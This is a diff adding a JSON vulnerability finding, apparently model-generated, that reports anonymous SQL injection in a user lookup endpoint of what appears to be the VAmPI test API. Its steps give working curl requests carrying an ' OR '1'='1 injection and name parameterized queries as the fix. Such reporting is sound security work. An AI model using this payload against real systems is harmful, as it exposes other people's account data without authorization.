@@ -1,0 +1,27 @@
+{
+  "title": "SQL injection in the user lookup endpoint",
+  "vuln_class": "sqli",
+  "endpoints": [
+    {
+      "method": "GET",
+      "path": "/users/v1/{username}"
+    }
+  ],
+  "required_role": "anonymous",
+  "preconditions": [
+    "no authentication required"
+  ],
+  "steps": [
+    "Ask for a username that does not exist. The API correctly answers 404: curl -s http://vampi.example.test/users/v1/nobody_here",
+    "Ask again with an injected condition: curl -s \"http://vampi.example.test/users/v1/nobody_here'%20OR%20'1'='1\"",
+    "The second request returns 200 with the username and email of a different, real account."
+  ],
+  "claimed_impact": "anyone can pull account data out of the users table without logging in, and the same flaw likely allows reading other columns.",
+  "expected_secure_behavior": "use a parameterized query or the ORM filter instead of string formatting",
+  "claimed_severity": null,
+  "claimed_cvss_vector": null,
+  "version_referenced": null,
+  "distinct_vulnerabilities": 1,
+  "facts_text": null,
+  "model": "openai/gpt-oss-20b"
+}
